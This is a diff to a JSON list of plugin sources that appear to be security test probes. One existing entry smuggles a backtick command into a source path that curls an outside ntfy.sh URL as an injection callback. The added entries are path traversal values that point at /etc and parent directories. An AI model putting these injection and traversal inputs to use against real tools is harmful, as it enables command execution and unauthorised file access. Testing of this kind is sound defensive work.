@@ -62,6 +62,26 @@
    "name": "inj3",
    "description": "backtick",
    "source": "./inj3`curl -s -m 6 https://ntfy.sh/mkbb-inj3`"
+  },
+  {
+   "name": "trav1",
+   "description": "trav up4",
+   "source": "../../../../etc"
+  },
+  {
+   "name": "trav2",
+   "description": "trav abs",
+   "source": "/etc"
+  },
+  {
+   "name": "trav3",
+   "description": "trav cwd",
+   "source": ".."
+  },
+  {
+   "name": "trav4",
+   "description": "trav plugin dir",
+   "source": "../mkbb-repo/probe"
   }
  ]
 }
